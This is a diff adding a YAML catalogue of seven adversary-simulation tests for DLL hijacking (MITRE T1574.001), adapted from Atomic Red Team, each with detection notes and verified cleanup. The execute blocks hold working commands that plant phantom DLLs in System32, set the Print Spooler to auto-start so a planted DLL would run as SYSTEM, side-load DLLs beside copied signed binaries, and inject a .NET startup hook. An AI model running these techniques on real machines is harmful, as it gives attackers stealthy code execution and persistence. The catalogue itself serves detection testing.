@@ -1,0 +1,444 @@
+attack_technique: T1574.001
+display_name: 'Hijack Execution Flow: DLL'
+tactics:
+  - execution
+  - stealth
+description: |
+  Adversaries make legitimate programs load their DLLs: by placing a DLL where the search order finds it before the real one, by copying a program next to their DLL (side-loading), by planting DLLs Windows looks for but does not ship (phantom DLLs), or through mechanisms such as .NET startup hooks. The trusted program then runs the attacker's code.
+defenses:
+  - Logging image loads (Sysmon 7) and alerting on system DLL names loaded from user-writable paths.
+  - Application control that also covers DLLs.
+tests:
+  - id: 111160a2-90dd-4bc0-aa99-eca59cb10962
+    name: PowerShell copied to %APPDATA% loads amsi.dll from beside it
+    description: Copies powershell.exe to %APPDATA%\updater.exe with a copy of amsi.dll next to it and starts it,
+      so the search order loads amsi.dll from %APPDATA% instead of System32. The DLL is the real one; the test shows
+      the load path an attacker would replace.
+    source:
+      type: art
+      art_guid: 8549ad4b-b5df-4a2d-a3d7-2aee9e7052a3
+      art_name: DLL Search Order Hijacking - amsi.dll
+      changes: The copied PowerShell prints where it loaded amsi.dll from, and success checks that it was %APPDATA%;
+        both files must not exist beforehand; cleanup removes them and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Test-Path "$env:APPDATA\updater.exe") -or (Test-Path "$env:APPDATA\amsi.dll")) { exit 1 } else
+          { exit 0 }
+        shell: powershell
+        description: '%APPDATA%\updater.exe and amsi.dll do not already exist'
+    execute:
+      shell: powershell
+      command: |
+        Copy-Item "$env:windir\System32\WindowsPowerShell\v1.0\powershell.exe" "$env:APPDATA\updater.exe"
+        Copy-Item "$env:windir\System32\amsi.dll" "$env:APPDATA\amsi.dll"
+        $m = & "$env:APPDATA\updater.exe" -NoProfile -Command '(Get-Process -Id $PID).Modules | Where-Object ModuleName -eq amsi.dll | ForEach-Object FileName'
+        Write-Output "amsi.dll loaded from: $m"
+        if ("$m" -notlike "$($env:APPDATA)*") { exit 1 }
+        exit 0
+    success_criteria: updater.exe loads amsi.dll from %APPDATA%.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:APPDATA\updater.exe" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:APPDATA\amsi.dll" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:APPDATA\updater.exe") -or (Test-Path "$env:APPDATA\amsi.dll")) { exit 1 } else
+        { exit 0 }
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program.
+      false_positives: Portable applications ship their own DLLs; the signal is system DLL names loaded from user
+        folders and new DLLs in System32 outside installers.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
+
+  - id: cccb23d2-da98-4585-b23a-78fb8828c54f
+    name: WinAppXRT.dll planted in System32 with APPX_PROCESS set
+    description: Copies a DLL into System32 as WinAppXRT.dll, a name Windows looks for but does not ship, and sets
+      APPX_PROCESS=1 in the user's environment, which makes processes try to load it. The DLL is a renamed copy of
+      amsi.dll, so nothing malicious runs.
+    source:
+      type: art
+      art_guid: 46ed938b-c617-429a-88dc-d49b5c9ffedb
+      art_name: Phantom Dll Hijacking - WinAppXRT.dll
+      changes: The runner saves and restores HKCU\Environment APPX_PROCESS exactly (ART deletes it); System32\WinAppXRT.dll
+        must not exist beforehand; success checks the DLL and the variable are in place; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          if exist %windir%\System32\WinAppXRT.dll exit /b 1
+          exit /b 0
+        shell: cmd
+        description: System32\WinAppXRT.dll does not exist
+    registry:
+      - key: HKCU\Environment
+        value: APPX_PROCESS
+    execute:
+      shell: cmd
+      command: |
+        copy /y %windir%\System32\amsi.dll "%APPDATA%\WinAppXRT.dll" >nul || exit /b 1
+        copy /y "%APPDATA%\WinAppXRT.dll" %windir%\System32\WinAppXRT.dll || exit /b 1
+        reg add "HKEY_CURRENT_USER\Environment" /v APPX_PROCESS /t REG_EXPAND_SZ /d "1" /f || exit /b 1
+        if not exist %windir%\System32\WinAppXRT.dll exit /b 1
+        exit /b 0
+    success_criteria: WinAppXRT.dll is in System32 and APPX_PROCESS is set.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "%windir%\System32\WinAppXRT.dll" >nul 2>&1
+        del /q "%APPDATA%\WinAppXRT.dll" >nul 2>&1
+      verify: |
+        if exist "%windir%\System32\WinAppXRT.dll" exit /b 1
+        if exist "%APPDATA%\WinAppXRT.dll" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program.
+      false_positives: Portable applications ship their own DLLs; the signal is system DLL names loaded from user
+        folders and new DLLs in System32 outside installers.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
+
+  - id: 398d0a47-c945-4cae-899e-c50d997225e5
+    name: ualapi.dll planted in System32 and the Print Spooler set to start automatically
+    description: Copies a DLL into System32 as ualapi.dll, which the Print Spooler loads at start-up although Windows
+      does not ship it, and sets the Spooler to start automatically, so the DLL would run as SYSTEM at the next boot.
+      The DLL is a renamed copy of amsi.dll.
+    source:
+      type: art
+      art_guid: 5898902d-c5ad-479a-8545-6f5ab3cfc87f
+      art_name: Phantom Dll Hijacking - ualapi.dll
+      changes: ART's sc config Spooler start=auto lacks the space sc.exe needs after start=, so it never changed anything;
+        the Spooler's original start type is saved and restored exactly by the runner (ART never restores it); System32\ualapi.dll
+        must not exist beforehand; the Spooler is not restarted, so the DLL is not loaded; success checks the DLL
+        is in place and the Spooler is set to automatic; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          if exist %windir%\System32\ualapi.dll exit /b 1
+          exit /b 0
+        shell: cmd
+        description: System32\ualapi.dll does not exist
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Services\Spooler
+        value: Start
+    execute:
+      shell: cmd
+      command: |
+        copy /y %windir%\System32\amsi.dll "%APPDATA%\ualapi.dll" >nul || exit /b 1
+        copy /y "%APPDATA%\ualapi.dll" %windir%\System32\ualapi.dll || exit /b 1
+        sc config Spooler start= auto || exit /b 1
+        reg query HKLM\SYSTEM\CurrentControlSet\Services\Spooler /v Start | findstr /c:"0x2" >nul || exit /b 1
+        exit /b 0
+    success_criteria: ualapi.dll is in System32 and the Spooler starts automatically.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "%windir%\System32\ualapi.dll" >nul 2>&1
+        del /q "%APPDATA%\ualapi.dll" >nul 2>&1
+      verify: |
+        if exist "%windir%\System32\ualapi.dll" exit /b 1
+        if exist "%APPDATA%\ualapi.dll" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program. ualapi.dll in System32 is a known Spooler persistence indicator.
+      false_positives: None; Windows does not ship ualapi.dll.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
+
+  - id: 046e32c0-b7d7-4952-b174-6a1e6ecaff19
+    name: libcurl.dll side-loaded by Notepad++'s GUP.exe
+    description: Runs Notepad++'s signed updater GUP.exe from a folder that also holds ART's libcurl.dll, which GUP.exe
+      loads and which starts Calculator.
+    source:
+      type: art
+      art_guid: 65526037-7079-44a9-bda1-2cb624838040
+      art_name: DLL Side-Loading using the Notepad++ GUP.exe binary
+      changes: GUP.exe and libcurl.dll come from the hash-pinned manifest at the commit ART uses and are copied into
+        the test's own folder (ART's default path points at T1574.002, where the files are not); success checks Calculator
+        started; cleanup stops only the GUP and Calculator processes the test started and removes the folder, and
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1574-001-gup
+      - tool: art-t1574-001-libcurl
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','GUP' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1574.001-gup-before.txt"
+        $d = "$env:TEMP\simtest-T1574.001-gup"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        Copy-Item "#{tool:art-t1574-001-gup}" "$d\GUP.exe"
+        Copy-Item "#{tool:art-t1574-001-libcurl}" "$d\libcurl.dll"
+        Start-Process -FilePath "$d\GUP.exe" -WorkingDirectory $d
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1574.001-gup-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Calculator starts from the side-loaded DLL.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.001-gup-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','GUP' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1574.001-gup" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1574.001-gup") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1574.001-gup-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.001-gup-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','GUP' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1574.001-gup-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program. GUP.exe outside a Notepad++ folder, or loading libcurl.dll from
+        a temporary folder.
+      false_positives: Portable applications ship their own DLLs; the signal is system DLL names loaded from user
+        folders and new DLLs in System32 outside installers.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
+
+  - id: 0d9efa68-6ea4-4f7e-b14e-6833d740ad4b
+    name: .NET startup hook loaded through DOTNET_STARTUP_HOOKS
+    description: Sets DOTNET_STARTUP_HOOKS to ART's preloader.dll and runs dotnet -h, so the .NET runtime loads and
+      runs the hook assembly, which starts Calculator.
+    source:
+      type: art
+      art_guid: d322cdd7-7d60-46e3-9111-648848da7c02
+      art_name: DLL Side-Loading using the dotnet startup hook environment variable
+      changes: ART's set DOTNET_STARTUP_HOOKS="..." keeps the quotes in the value, so the runtime looked for a path
+        with quotes in it; this test sets the variable for the dotnet process only, without quotes; preloader.dll
+        comes from the hash-pinned manifest; the .NET SDK must already be installed (ART installs it with winget);
+        success checks Calculator started; cleanup stops only the Calculator the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1574-001-preloader
+      - check: if ((Get-Command dotnet -ErrorAction SilentlyContinue) -and (& dotnet --list-sdks)) { exit 0 } else
+          { exit 1 }
+        shell: powershell
+        description: The .NET SDK is installed
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1574.001-dotnet-before.txt"
+        $env:DOTNET_STARTUP_HOOKS = "#{tool:art-t1574-001-preloader}"
+        & dotnet -h | Out-Null
+        Remove-Item Env:\DOTNET_STARTUP_HOOKS
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1574.001-dotnet-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The startup hook runs and Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.001-dotnet-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1574.001-dotnet-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.001-dotnet-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1574.001-dotnet-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program. DOTNET_STARTUP_HOOKS in a process's environment is rare outside
+        development machines.
+      false_positives: Developers use startup hooks for diagnostics.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
+
+  - id: 3f11d33e-a8e4-4580-99a3-6fbf0377babd
+    name: KeyScrambler.exe run from TEMP looks for KeyScramblerIE.dll beside it
+    description: 'Installs KeyScrambler, copies its signed KeyScrambler.exe to a temporary folder and runs it there,
+      where it tries to load KeyScramblerIE.dll from its own folder: the side-loading opportunity attackers used.'
+    source:
+      type: art
+      art_guid: c095ad8e-4469-4d33-be9d-6f6d1fb21585
+      art_name: DLL Search Order Hijacking,DLL Sideloading Of KeyScramblerIE.DLL Via KeyScrambler.EXE
+      changes: The installer comes from the manifest (its download is always the latest version, so pin the hash you
+        verify); KeyScrambler must not already be installed, so cleanup never removes your copy; KeyScrambler installs
+        a keyboard filter driver, and uninstalling it may need a reboot to finish; the 'missing DLL' error is closed
+        by the test; success checks KeyScrambler.exe ran from the temporary folder; cleanup stops it, uninstalls KeyScrambler
+        and removes the folder, and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    dependencies:
+      - tool: keyscrambler-setup
+      - check: if (Test-Path "${env:ProgramFiles(x86)}\KeyScrambler") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: KeyScrambler is not already installed
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'KeyScrambler' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1574.001-ks-before.txt"
+        Start-Process -FilePath "#{tool:keyscrambler-setup}" -ArgumentList "/S" -Wait
+        if (-not (Test-Path "${env:ProgramFiles(x86)}\KeyScrambler\KeyScrambler.exe")) { Write-Error "KeyScrambler did not install"; exit 1 }
+        $d = "$env:TEMP\simtest-T1574.001-keyscrambler"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        Copy-Item "${env:ProgramFiles(x86)}\KeyScrambler\KeyScrambler.exe" "$d\KeyScrambler.exe"
+        Start-Process -FilePath "$d\KeyScrambler.exe" -WorkingDirectory $d
+        Start-Sleep -Seconds 5
+        $p = @(Get-Process -Name 'KeyScrambler' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1574.001-ks-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }) | Where-Object { $_.Path -like "$d*" }
+        $p | Stop-Process -Force -ErrorAction SilentlyContinue
+        if (-not $p) { exit 1 }
+        exit 0
+      timeout_seconds: 900
+    success_criteria: KeyScrambler.exe runs from the temporary folder.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.001-ks-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'KeyScrambler' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        if (Test-Path "${env:ProgramFiles(x86)}\KeyScrambler\Uninstall.exe") { Start-Process -FilePath "${env:ProgramFiles(x86)}\KeyScrambler\Uninstall.exe" -ArgumentList "/S" -Wait }
+        Start-Sleep -Seconds 5
+        Remove-Item "$env:TEMP\simtest-T1574.001-keyscrambler" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path "$env:TEMP\simtest-T1574.001-keyscrambler") -or (Test-Path "${env:ProgramFiles(x86)}\KeyScrambler\KeyScrambler.exe")) { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1574.001-ks-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1574.001-ks-before.txt")
+        if (@(Get-Process -Name 'KeyScrambler' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1574.001-ks-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program. Signed binaries copied out of Program Files into TEMP and run there.
+      false_positives: None for copies in TEMP.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
+
+  - id: 954b26e7-7cae-4110-b5aa-f9713705c4c6
+    name: ntprint.exe copied to a user folder loads ntprint.dll from beside it
+    description: Copies System32\ntprint.exe into a user folder next to ART's ntprint.dll and runs it, so the search
+      order loads the planted DLL, which shows a message box.
+    source:
+      type: art
+      art_guid: e96b8105-d7f7-484e-8d81-2d0c7086971b
+      art_name: DLL Search Order Hijacking - ntprint
+      changes: ART's ntprint.dll comes from the hash-pinned manifest; the folder is the test's own under TEMP instead
+        of %USERPROFILE%\atomic; the message box would wait for a click, so the test checks the DLL was loaded from
+        the folder and then stops ntprint.exe; cleanup removes the folder and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1574-001-ntprint
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1574.001-ntprint"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        Copy-Item "#{tool:art-t1574-001-ntprint}" "$d\ntprint.dll"
+        Copy-Item "$env:windir\System32\ntprint.exe" "$d\ntprint.exe"
+        $p = Start-Process -FilePath "$d\ntprint.exe" -ArgumentList "PSetupElevatedLegacyPrintDriverInstallW {}" -WorkingDirectory $d -PassThru
+        Set-Content -Path "$env:TEMP\simtest-T1574.001-ntprint.pid" -Value $p.Id
+        Start-Sleep -Seconds 4
+        $loaded = $false
+        try { $loaded = [bool]((Get-Process -Id $p.Id -ErrorAction Stop).Modules | Where-Object { $_.FileName -like "$d\ntprint.dll" }) } catch {}
+        Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+        if (-not $loaded) { Write-Error "ntprint.dll was not loaded from the test folder (the process may have exited or been blocked)"; exit 1 }
+        exit 0
+    success_criteria: ntprint.exe loads ntprint.dll from the test folder.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1574.001-ntprint.pid") {
+          $id = [int](Get-Content "$env:TEMP\simtest-T1574.001-ntprint.pid" -Raw).Trim()
+          $p = Get-Process -Id $id -ErrorAction SilentlyContinue
+          if ($p -and $p.ProcessName -eq "ntprint") { Stop-Process -Id $id -Force }
+          Remove-Item "$env:TEMP\simtest-T1574.001-ntprint.pid" -Force
+        }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1574.001-ntprint" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1574.001-ntprint") -or (Test-Path "$env:TEMP\simtest-T1574.001-ntprint.pid"))
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Signed or system binaries run from user-writable folders next to DLLs with system names (Sysmon 7 shows
+        the DLL loaded from the wrong folder), new DLLs in System32 with names Windows looks for but does not ship
+        (WinAppXRT.dll, ualapi.dll), APPX_PROCESS in HKCU\Environment, DOTNET_STARTUP_HOOKS set for a process, and
+        processes started by the hijacked program. ntprint.exe outside System32.
+      false_positives: None.
+    references:
+      - https://attack.mitre.org/techniques/T1574/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1574.001/T1574.001.yaml
